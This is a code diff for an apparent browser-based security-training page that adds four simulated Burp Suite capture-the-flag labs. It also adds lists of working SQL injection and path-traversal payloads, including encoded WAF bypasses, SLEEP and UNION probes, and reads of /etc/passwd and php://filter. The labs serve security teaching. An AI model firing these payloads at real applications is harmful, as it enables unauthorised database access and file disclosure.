@@ -18,7 +18,7 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
     <link rel="preconnect" href="https://fonts.googleapis.com" />
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
     <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;600;700;800&display=swap" rel="stylesheet" />
-    <style>
+    <style is:global>
       :root{
         --bg:#050507; --panel:#0b0b12; --panel2:#11111a; --line:#1e1e2e;
         --txt:#e2e8f0; --muted:#8b93a7; --purple:#7c3aed; --green:#00ff41;
@@ -134,6 +134,33 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
       .backbar button{background:transparent;border:1px solid var(--line);color:var(--muted);font-family:inherit;font-size:12px;font-weight:700;padding:7px 12px;border-radius:8px;cursor:pointer}
       .backbar button:hover{color:var(--txt);border-color:#3b2f66}
 
+      /* ── Burp Suite track (payloads/templates mirror server/src/agent/burp_toolkit.py) ── */
+      .grp{font-size:9.5px;letter-spacing:.14em;text-transform:uppercase;color:#8b93a7;padding:12px 8px 4px;font-weight:800}
+      .grp:first-of-type{padding-top:6px}
+      .tutcard{margin-bottom:14px;border:1px solid #2a2450;background:linear-gradient(180deg,#0c0a17,#0a0a11);border-radius:14px;padding:14px}
+      .tutcard h3{font-size:13.5px;font-weight:800}
+      .tutcard .lead{color:var(--muted);font-size:11.5px;margin-top:4px;line-height:1.5}
+      .tutcard .lead b{color:#a78bfa}
+      .tutsteps{display:grid;grid-template-columns:repeat(auto-fit,minmax(190px,1fr));gap:8px;margin-top:12px}
+      .tutstep{border:1px solid var(--line);background:#0a0a11;border-radius:10px;padding:9px 10px;min-width:0}
+      .tutstep b{color:#a78bfa;font-size:10.5px;letter-spacing:.05em;text-transform:uppercase}
+      .tutstep p{color:#b7bfcd;font-size:11.5px;margin-top:3px;line-height:1.45}
+      .reqpre{margin-top:10px;background:#050509;border:1px solid var(--line);border-radius:8px;padding:9px;font-size:11.5px;color:#cdd5e3;white-space:pre-wrap;word-break:break-word;overflow-x:auto}
+      .reqpre .h{color:#60a5fa}
+      .plist{margin-top:10px;border:1px solid var(--line);border-radius:8px;max-height:190px;overflow:auto;background:#050509}
+      .plist .prow{display:flex;gap:8px;justify-content:space-between;align-items:center;border-bottom:1px solid #12121d;padding:4px 9px;font-size:11.5px;color:#cdd5e3}
+      .plist .prow:last-child{border-bottom:0}
+      .plist .prow .pl{min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;font-family:inherit}
+      .plist .prow .st{flex:0 0 auto;font-weight:800;font-size:10.5px;color:var(--muted)}
+      .plist .prow.hit{background:#0a1a11}
+      .plist .prow.hit .pl{color:var(--green)}
+      .plist .prow.hit .st{color:var(--green)}
+      .tutbox{margin-top:12px;border:1px solid #2a2450;background:#0b0917;border-radius:10px;padding:10px 12px}
+      .tutbox h4{font-size:10px;letter-spacing:.12em;text-transform:uppercase;color:#a78bfa;font-weight:800}
+      .tutbox ol{margin:8px 0 0;padding-left:18px;color:#c6cdda;font-size:12px}
+      .tutbox li{margin:5px 0}
+      .tutbox code{background:#171727;border:1px solid var(--line);border-radius:5px;padding:1px 6px;color:var(--green);font-size:11.5px;word-break:break-all}
+
       /* footer credit (CLAUDE.md §21) */
       footer{padding:26px 18px 34px;text-align:center;border-top:1px solid var(--line);margin-top:10px}
       .credit{display:inline-flex;flex-wrap:wrap;align-items:center;justify-content:center;gap:8px;max-width:100%;border:1px solid #00ff4140;background:#00ff410d;border-radius:999px;padding:7px 14px;font-size:12px;transition:.2s}
@@ -148,6 +175,7 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
 
       /* ── responsive ── */
       @media (max-width:900px){
+        .side .grp{display:none}
         .shell{grid-template-columns:minmax(0,1fr);padding:8px 12px 30px;gap:12px}
         .side{position:static;max-height:none;display:flex;gap:8px;overflow-x:auto;padding:8px;scrollbar-width:thin}
         .side h2{display:none}
@@ -187,7 +215,9 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
     <section class="hero">
       <h1>Hakster <span class="g">Labs</span></h1>
       <p>Interactive security simulations. Every target below is a fake app that runs entirely in your browser —
-        nothing is sent anywhere and no real system is touched. Break the simulated target, capture the flag, learn the class of bug.</p>
+        nothing is sent anywhere and no real system is touched. Break the simulated target, capture the flag, learn the class of bug.
+        A new <b style="color:#a78bfa">Burp Suite track</b> mirrors Proxy → Repeater → Intruder → Decoder using the payload
+        lists and request templates from our own Burp toolkit.</p>
       <div class="score">
         <div class="bar"><i id="score-bar"></i></div>
         <span class="lbl"><span id="score-done">0</span>/<span id="score-total">8</span> labs · <span class="pts" id="score-pts">0</span> pts</span>
@@ -245,6 +275,13 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
       'use strict';
 
       /* ───────────────────────── lab catalogue ───────────────────────── */
+      /* Exact payload sets emitted by server/src/agent/burp_toolkit.py.
+         Keep in sync with PAYLOAD_SETS there — this is real Intruder fodder, not filler. */
+      var BURP_PAYLOADS = {
+        sqli: ["'", "%27", "%2527", "\"", "%22", "%2522", "')", "%27%29", "%2527%2529", "'-- -", "%27--%20-", "%2527--%2520-", "'#", "%27%23", "%2527%2523", "1' OR '1'='1", "1%27%20OR%20%271%27%3D%271", "1%2527%2520OR%2520%25271%2527%253D%25271", "1' OR '1'='1'-- -", "1%27%20OR%20%271%27%3D%271%27--%20-", "1%2527%2520OR%2520%25271%2527%253D%25271%2527--%2520-", "1\" OR \"1\"=\"1", "1%22%20OR%20%221%22%3D%221", "1%2522%2520OR%2520%25221%2522%253D%25221", "' OR 1=1-- -", "%27%20OR%201%3D1--%20-", "%2527%2520OR%25201%253D1--%2520-", "admin'-- -", "admin%27--%20-", "admin%2527--%2520-", "1 AND 1=1", "1%20AND%201%3D1", "1%2520AND%25201%253D1", "1 AND 1=2", "1%20AND%201%3D2", "1%2520AND%25201%253D2", "1' AND SLEEP(5)-- -", "1%27%20AND%20SLEEP%285%29--%20-", "1%2527%2520AND%2520SLEEP%25285%2529--%2520-", "1); WAITFOR DELAY '0:0:5'--", "1%29%3B%20WAITFOR%20DELAY%20%270%3A0%3A5%27--", "1%2529%253B%2520WAITFOR%2520DELAY%2520%25270%253A0%253A5%2527--", "' UNION SELECT NULL-- -", "%27%20UNION%20SELECT%20NULL--%20-", "%2527%2520UNION%2520SELECT%2520NULL--%2520-", "' UNION SELECT NULL,NULL-- -", "%27%20UNION%20SELECT%20NULL%2CNULL--%20-", "%2527%2520UNION%2520SELECT%2520NULL%252CNULL--%2520-"],
+        lfi: ["../../../../etc/passwd", "..%2F..%2F..%2F..%2Fetc%2Fpasswd", "..%252F..%252F..%252F..%252Fetc%252Fpasswd", "....//....//....//etc/passwd", "....%2F%2F....%2F%2F....%2F%2Fetc%2Fpasswd", "....%252F%252F....%252F%252F....%252F%252Fetc%252Fpasswd", "..%2f..%2f..%2f..%2fetc%2fpasswd", "..%252f..%252f..%252f..%252fetc%252fpasswd", "..%25252f..%25252f..%25252f..%25252fetc%25252fpasswd", "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd", "%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd", "%25252e%25252e%25252f%25252e%25252e%25252f%25252e%25252e%25252fetc%25252fpasswd", "/etc/passwd%00", "%2Fetc%2Fpasswd%2500", "%252Fetc%252Fpasswd%252500", "php://filter/convert.base64-encode/resource=index.php", "php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3Dindex.php", "php%253A%252F%252Ffilter%252Fconvert.base64-encode%252Fresource%253Dindex.php", "....\\\\....\\\\....\\\\windows\\\\win.ini", "....%5C%5C....%5C%5C....%5C%5Cwindows%5C%5Cwin.ini", "....%255C%255C....%255C%255C....%255C%255Cwindows%255C%255Cwin.ini", "../../../../etc/hosts", "..%2F..%2F..%2F..%2Fetc%2Fhosts", "..%252F..%252F..%252F..%252Fetc%252Fhosts"]
+      };
+
       var LABS = [
         {
           id: 'xss-reflected', title: 'Reflected XSS', tag: 'Web', diff: 'easy', points: 10,
@@ -633,6 +670,231 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
               }
             });
           }
+        },
+        {
+          id: 'burp-repeater', title: 'Burp · Repeater — Price Tampering', tag: 'Burp Suite', track: 'Burp Suite', diff: 'easy', points: 10,
+          flag: 'HKS{burp_repeater_price_7a}',
+          summary: 'Intercept a checkout, send it to Repeater, edit the client-supplied price, and forward it.',
+          scenario: '<b>Acme Pay</b> posts the cart to <code>/api/cart/checkout</code>. The server reads the <b>price</b> straight out of the JSON body instead of looking it up from the SKU. Send the request through Repeater with a price you choose.',
+          tut: [
+            'Proxy → Intercept is on; add <code>acme-pay.test</code> to target scope.',
+            'Click Checkout in the browser, then <b>Send to Repeater</b> (<code>Ctrl+R</code>).',
+            'In Repeater, edit <code>"price":8999</code> to <code>"price":1</code> and press <b>Send</b>.',
+            'Burp recalculates <code>Content-Length</code> for you — read the 200 response.'
+          ],
+          hints: [
+            'The server trusts the number in the body, not the one in its database.',
+            'The price is in cents, so 8999 is $89.99 — you can send any integer.',
+            'Change <code>"price":8999</code> to <code>"price":1</code> and Send.'
+          ],
+          mount: function (el, win) {
+            var RAW = 'POST /api/cart/checkout HTTP/1.1\nHost: acme-pay.test\nUser-Agent: Burp/Repeater\nContent-Type: application/json\nContent-Length: 36\n\n{"sku":"TV-55","qty":1,"price":8999}';
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Repeater — acme-pay.test</div>' +
+              '<div class="sim-body">' +
+              '<div class="field"><label>Raw request</label><textarea id="rq-req" spellcheck="false" style="min-height:150px;font-size:12px"></textarea></div>' +
+              '<div class="row"><button class="btn" id="rq-send" type="button">Send ▶</button>' +
+              '<button class="btn ghost" id="rq-reset" type="button">Reset request</button></div>' +
+              '<div class="out" id="rq-out"><span class="m">Repeater idle — no request sent yet.</span></div>' +
+              '</div></div>';
+            var ta = el.querySelector('#rq-req'), out = el.querySelector('#rq-out');
+            ta.value = RAW;
+            el.querySelector('#rq-reset').addEventListener('click', function () { ta.value = RAW; out.innerHTML = '<span class="m">Request restored.</span>'; });
+            el.querySelector('#rq-send').addEventListener('click', function () {
+              var raw = ta.value || '';
+              var parts = raw.split(/\r?\n\r?\n/);
+              var body = parts.length > 1 ? parts.slice(1).join('\n\n') : '';
+              var o;
+              try { o = JSON.parse(body); } catch (e) { out.textContent = 'HTTP/1.1 400 Bad Request\n\n{"error":"malformed JSON body"}'; return; }
+              var sku = String(o.sku || ''), qty = Number(o.qty) || 0, price = Number(o.price);
+              if (!sku) { out.textContent = 'HTTP/1.1 400 Bad Request\n\n{"error":"sku required"}'; return; }
+              if (!isFinite(price) || price < 0) { out.textContent = 'HTTP/1.1 400 Bad Request\n\n{"error":"price must be a number"}'; return; }
+              var real = sku === 'TV-55' ? 8999 : 0;
+              // VULNERABLE BY DESIGN: the server prices the order from the client-supplied unitPrice.
+              var total = price * (qty || 1);
+              var resp = 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"ok":true,"sku":"' + sku +
+                '","qty":' + (qty || 1) + ',"unitPrice":' + price + ',"total":' + total + ',"msrp":' + real + '}';
+              out.textContent = resp;
+              if (price <= 1 && (qty || 1) >= 1) {
+                out.textContent = resp + '\n\n# order accepted at $' + (total / 100).toFixed(2) + '   flag: ' + LAB_FIND('burp-repeater').flag;
+                win();
+              }
+            });
+          }
+        },
+        {
+          id: 'burp-intruder', title: 'Burp · Intruder — Payload List Attack', tag: 'Burp Suite', track: 'Burp Suite', diff: 'medium', points: 15,
+          flag: 'HKS{burp_intruder_encoding_31}',
+          summary: 'A WAF blocks a raw quote. Send a payload list at the login and find the encoded bypass that still works.',
+          scenario: '<b>Acme Admin</b> concatenates <code>username</code> into its login query. Its WAF rejects any request containing a bare <code>\'</code> — but the query is URL-decoded on the way in. Mark the injection point, load a payload set, and run the attack.',
+          tut: [
+            'Right-click the <code>username</code> value → <b>Send to Intruder</b>.',
+            'Clear <code>§</code> markers and wrap only the value: <code>username=§payload§</code>.',
+            'Payloads → Simple list → the set below (the exact list our toolkit emits).',
+            'Sort the results by <b>Status</b> / <b>Length</b>: one row breaks the pattern.'
+          ],
+          hints: [
+            'A lone <code>\'</code> is blocked by the WAF — encoded forms are not.',
+            'The app decodes the value before building the query.',
+            'Look for a payload that decodes to <code>admin\'-- -</code>, e.g. <code>admin%27--%20-</code>.'
+          ],
+          mount: function (el, win) {
+            var SETS = { sqli: BURP_PAYLOADS.sqli, lfi: BURP_PAYLOADS.lfi };
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Intruder — acme-admin.test /login</div>' +
+              '<div class="sim-body">' +
+              '<div class="row"><div class="field" style="flex:1 1 150px"><label>Payload set</label><select id="in-set">' +
+              '<option value="sqli">sqli (' + SETS.sqli.length + ')</option><option value="lfi">lfi (' + SETS.lfi.length + ')</option></select></div>' +
+              '<div class="field" style="flex:1 1 150px"><label>Attack type</label><select id="in-type"><option>Sniper</option><option>Battering ram</option><option>Pitchfork</option></select></div>' +
+              '<button class="btn" id="in-run" type="button">Start attack ▶</button></div>' +
+              '<div class="qbox">POST /login HTTP/1.1\nHost: acme-admin.test\nContent-Type: application/x-www-form-urlencoded\n\nusername=<span class="k">§payload§</span>&amp;password=x</div>' +
+              '<div class="plist" id="in-list"><div class="prow"><span class="pl m">results appear here as the attack runs…</span><span class="st"></span></div></div>' +
+              '<div class="out" id="in-out"><span class="m">Attack idle.</span></div>' +
+              '</div></div>';
+            var sel = el.querySelector('#in-set'), list = el.querySelector('#in-list'), out = el.querySelector('#in-out'), btn = el.querySelector('#in-run');
+            function dec1(s) { try { return decodeURIComponent(s); } catch (e) { return s; } }
+            function attempt(p) {
+              if (p.indexOf("'") !== -1) return { code: 403, len: 27, note: 'WAF: raw quote blocked' };
+              var u1 = dec1(p), u2 = dec1(u1);
+              var taut = /(\bOR\b\s+1\s*=\s*1)/i;
+              var adminBypass = /^admin'\s*--/;
+              if (adminBypass.test(u1) || adminBypass.test(u2) || taut.test(u1) || taut.test(u2)) {
+                return { code: 200, len: 512, ok: true };
+              }
+              return { code: 401, len: 41, note: 'invalid credentials' };
+            }
+            btn.addEventListener('click', function () {
+              var rows = SETS[sel.value] || [];
+              list.innerHTML = '';
+              out.innerHTML = '<span class="m">Running ' + rows.length + ' payloads…</span>';
+              btn.disabled = true;
+              var i = 0, hits = 0, found = false;
+              function step() {
+                if (i >= rows.length) {
+                  btn.disabled = false;
+                  if (!found) out.innerHTML = '<span class="r">✖ No bypass in this set.</span> Every payload returned 401/403 — try the other set.';
+                  return;
+                }
+                var p = rows[i], r = attempt(p);
+                var row = document.createElement('div');
+                row.className = 'prow' + (r.ok ? ' hit' : '');
+                row.innerHTML = '<span class="pl">' + esc(p) + '</span><span class="st">' + (r.ok ? '200 ✓' : r.code) + ' · ' + r.len + 'B</span>';
+                list.appendChild(row);
+                list.scrollTop = list.scrollHeight;
+                if (r.ok && !found) {
+                  found = true;
+                  out.textContent = 'HTTP/1.1 200 OK\nContent-Type: text/html\n\n<h2>Dashboard</h2>Welcome back, <b>admin</b>.\n\n# payload decoded to: admin\'-- -\n# WAF never saw a raw quote.  flag: ' + LAB_FIND('burp-intruder').flag;
+                  win();
+                }
+                i++;
+                setTimeout(step, 22);
+              }
+              step();
+            });
+          }
+        },
+        {
+          id: 'burp-decoder', title: 'Burp · Decoder — Double-encoded Traversal', tag: 'Burp Suite', track: 'Burp Suite', diff: 'medium', points: 15,
+          flag: 'HKS{burp_decoder_252e_5c}',
+          summary: 'The proxy rejects ../ and ..%2F, but the app decodes twice. Encode your traversal one level deeper and send it.',
+          scenario: '<b>Acme Files</b> serves <code>/download?file=</code>. A filter rejects any value containing <code>../</code> or <code>..%2F</code>, then the app decodes the parameter twice before opening the file. Get to <code>/etc/passwd</code>.',
+          tut: [
+            'Send the request to <b>Decoder</b> (or use the pane below).',
+            'Each <b>URL-encode</b> press adds one level — <code>../</code> → <code>..%2F</code> → <code>..%252F</code>.',
+            'Encode twice so the filter sees <code>..%252F</code>, then <b>Send to target</b>.',
+            'The app decodes twice and lands on the real path.'
+          ],
+          hints: [
+            'The filter looks for <code>../</code> and <code>..%2F</code> — not <code>..%252F</code>.',
+            'Two decodes happen inside the app, so encode the payload twice.',
+            'Try: <code>..%252F..%252F..%252F..%252Fetc%252Fpasswd</code>'
+          ],
+          mount: function (el, win) {
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Decoder — acme-file.test /download</div>' +
+              '<div class="sim-body">' +
+              '<div class="field"><label>Payload</label><input id="dc-p" type="text" value="../../../../etc/passwd" spellcheck="false" autocomplete="off"></div>' +
+              '<div class="row"><button class="btn ghost" id="dc-enc" type="button">URL-encode ▸</button>' +
+              '<button class="btn ghost" id="dc-dec" type="button">◂ URL-decode</button>' +
+              '<button class="btn" id="dc-send" type="button">Send to target ▶</button></div>' +
+              '<div class="qbox">GET /download?file=<span class="k" id="dc-q">…</span> HTTP/1.1<br>Host: acme-file.test</div>' +
+              '<div class="out" id="dc-out"><span class="m">Edit the payload, then send it.</span></div>' +
+              '</div></div>';
+            var p = el.querySelector('#dc-p'), out = el.querySelector('#dc-out'), q = el.querySelector('#dc-q');
+            function paint() { q.textContent = p.value || '…'; }
+            p.addEventListener('input', paint); paint();
+            el.querySelector('#dc-enc').addEventListener('click', function () { p.value = encodeURIComponent(p.value); paint(); });
+            el.querySelector('#dc-dec').addEventListener('click', function () { try { p.value = decodeURIComponent(p.value); } catch (e) {} paint(); });
+            el.querySelector('#dc-send').addEventListener('click', function () {
+              var raw = p.value || '';
+              var blocked = /\.\.\//.test(raw) || /\.\.%2f/i.test(raw);
+              if (blocked) {
+                out.textContent = 'HTTP/1.1 403 Forbidden\n\n# WAF: traversal sequence rejected before the app decoded it.\n# That was the filter, not the file server.';
+                return;
+              }
+              var d1 = raw; try { d1 = decodeURIComponent(raw); } catch (e) {}
+              var d2 = d1; try { d2 = decodeURIComponent(d1); } catch (e) {}
+              if (/\/etc\/(passwd|hosts)/.test(d2) && /\.\./.test(d2)) {
+                out.textContent = 'HTTP/1.1 200 OK\nContent-Type: text/plain\n\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\n\n# resolved path: ' + d2 + '\n# filter saw: ' + raw + '   flag: ' + LAB_FIND('burp-decoder').flag;
+                win();
+              } else {
+                out.textContent = 'HTTP/1.1 404 Not Found\n\n# decoded once: ' + d1 + '\n# decoded twice: ' + d2 + '\n# still not a readable path — encode one level deeper.';
+              }
+            });
+          }
+        },
+        {
+          id: 'burp-interceptor', title: 'Burp · Proxy — Intercept the Response', tag: 'Burp Suite', track: 'Burp Suite', diff: 'hard', points: 25,
+          flag: 'HKS{burp_response_tamper_f0}',
+          summary: 'The admin UI trusts a role field in the JSON response. Intercept the response and change it before it reaches the browser.',
+          scenario: '<b>Acme Portal</b> decides what to render from <code>role</code> and <code>isAdmin</code> in the response body. The server checked your session, but the browser believes whatever the response says. Turn Intercept on, load the page, edit the response, forward it.',
+          tut: [
+            'Proxy → Options → <b>Intercept responses</b> on.',
+            'Load <code>/account</code>; the response is held before it reaches the browser.',
+            'Edit <code>"role":"user"</code> → <code>"role":"admin"</code> and <code>"isAdmin":false</code> → <code>true</code>.',
+            'Click <b>Forward</b> — the client now renders the admin panel.'
+          ],
+          hints: [
+            'The response body is plain JSON, and the page decides authorization from it.',
+            'Nothing stops you changing what the browser receives.',
+            'Set both <code>"role":"admin"</code> and <code>"isAdmin":true</code>.'
+          ],
+          mount: function (el, win) {
+            var BODY = '{"user":"guest_4821","role":"user","isAdmin":false,"plan":"free"}';
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Proxy — acme-portal.test /account</div>' +
+              '<div class="sim-body">' +
+              '<div class="row" style="align-items:center;margin-bottom:4px"><label style="display:flex;gap:8px;align-items:center;color:#cdd5e3;font-size:12px;text-transform:none;letter-spacing:0"><input type="checkbox" id="ip-on" checked> Intercept responses</label>' +
+              '<button class="btn" id="ip-load" type="button">Load /account ▶</button></div>' +
+              '<div id="ip-wrap" style="display:none"><div class="field" style="margin-top:8px"><label>Intercepted response — edit, then Forward</label>' +
+              '<textarea id="ip-res" spellcheck="false" style="min-height:130px;font-size:12px"></textarea></div>' +
+              '<button class="btn green" id="ip-fwd" type="button">Forward ▶</button></div>' +
+              '<div class="out" id="ip-out"><span class="m">Intercept armed — no response captured yet.</span></div>' +
+              '</div></div>';
+            var on = el.querySelector('#ip-on'), wrap = el.querySelector('#ip-wrap'), res = el.querySelector('#ip-res'),
+                out = el.querySelector('#ip-out'), fwd = el.querySelector('#ip-fwd');
+            el.querySelector('#ip-load').addEventListener('click', function () {
+              if (!on.checked) {
+                out.textContent = 'HTTP/1.1 200 OK\n\n' + BODY + '\n\n# forwarded untouched — role is still "user". Turn Intercept on to change it.';
+                return;
+              }
+              wrap.style.display = 'block';
+              res.value = 'HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: ' + BODY.length + '\n\n' + BODY;
+              out.innerHTML = '<span class="m">Response held in Proxy — edit it, then Forward.</span>';
+            });
+            fwd.addEventListener('click', function () {
+              var txt = res.value || '', parts = txt.split(/\r?\n\r?\n/), body = parts.length > 1 ? parts.slice(1).join('\n\n') : '';
+              var o = null;
+              try { o = JSON.parse(body); } catch (e) { out.textContent = 'HTTP/1.1 502 Bad Gateway\n\n# response body is no longer valid JSON — the browser gets an error page.'; return; }
+              var admin = (String(o.role || '').toLowerCase() === 'admin') || o.isAdmin === true;
+              if (admin) {
+                out.textContent = 'HTTP/1.1 200 OK\n\n' + body + '\n\n# browser rendered: <div class="admin-panel">Admin console</div>\n# the server never authorized this — the client trusted the body.  flag: ' + LAB_FIND('burp-interceptor').flag;
+                win();
+              } else {
+                out.textContent = 'HTTP/1.1 200 OK\n\n' + body + '\n\n# browser rendered: "You do not have access." — role is still "user".';
+              }
+            });
+          }
         }
       ];
 
@@ -671,8 +933,11 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
       function buildSidebar() {
         var side = document.getElementById('side');
         var html = '<h2>Labs</h2>';
+        var lastTrack = null;
         for (var i = 0; i < LABS.length; i++) {
           var L = LABS[i];
+          var tr = L.track || 'Core labs';
+          if (tr !== lastTrack) { html += '<div class="grp">' + esc(tr) + '</div>'; lastTrack = tr; }
           html += '<button class="labitem" data-id="' + L.id + '" type="button">' +
             '<span class="dot"></span>' +
             '<span class="nm">' + esc(L.title) + '</span>' +
@@ -694,6 +959,16 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
           '<div><div style="font-weight:800;font-size:14px">Choose a target</div>' +
           '<div style="color:var(--muted);font-size:12px;margin-top:3px">' + LABS.length + ' simulations · all client-side · capture the flag in each.</div></div>' +
           '<div class="pts-badge">' + doneCount() + '/' + LABS.length + ' solved</div></div></div>' +
+          '<div class="tutcard"><h3>🧰 Burp Suite track</h3>' +
+          '<div class="lead">Four labs that follow the real Burp workflow — intercept, Repeater, Intruder, Decoder. The payload lists and request templates below are the exact ones our <b>burp_toolkit.py</b> emits for the Burp agent.</div>' +
+          '<div class="tutsteps">' +
+            '<div class="tutstep"><b>1 · Proxy</b><p>Scope the target, Intercept on, capture the request and <b>Send to Repeater</b>.</p></div>' +
+            '<div class="tutstep"><b>2 · Repeater</b><p>Edit the raw request by hand and resend. This is where a trusted client value becomes a bug.</p></div>' +
+            '<div class="tutstep"><b>3 · Intruder</b><p>Drop a payload set into a marked position and run the attack — status and length show which payload won.</p></div>' +
+            '<div class="tutstep"><b>4 · Decoder</b><p>Walk encodings up and down until the filter no longer recognises the payload.</p></div>' +
+          '</div>' +
+          '<div class="reqpre"><span class="h">Repeater template — burp_toolkit.py --request post-json</span>\nPOST /api/v1/thing HTTP/1.1\nHost: example.com\nUser-Agent: haksterAI\nContent-Type: application/json\n\n{"username":"admin","id":1}</div>' +
+          '</div>' +
           '<div class="dash-grid">';
         for (var i = 0; i < LABS.length; i++) {
           var L = LABS[i];
@@ -729,6 +1004,7 @@ const haksterBuildId = typeof __HAKSTER_BUILD_ID__ !== 'undefined' ? __HAKSTER_B
           (done[L.id] ? '<span class="chip" style="color:var(--green);border-color:#134e2e">✓ solved</span>' : '') + '</div></div></div>' +
           '<p class="lab-summary">' + esc(L.summary) + '</p>' +
           '<div class="scenario">🧪 ' + L.scenario + '</div>' +
+          (L.tut ? '<div class="tutbox"><h4>Burp workflow</h4><ol><li>' + L.tut.join('</li><li>') + '</li></ol></div>' : '') +
           '<div id="lab-body"></div>' +
           '<div class="hints"><button id="hint-toggle" type="button">💡 Show hints</button><ol id="hint-list">' + hints + '</ol></div>' +
           '<div class="flagwin" id="lab-flag"><div class="t">🚩 Flag captured</div><div class="f" id="lab-flag-txt"></div>' +
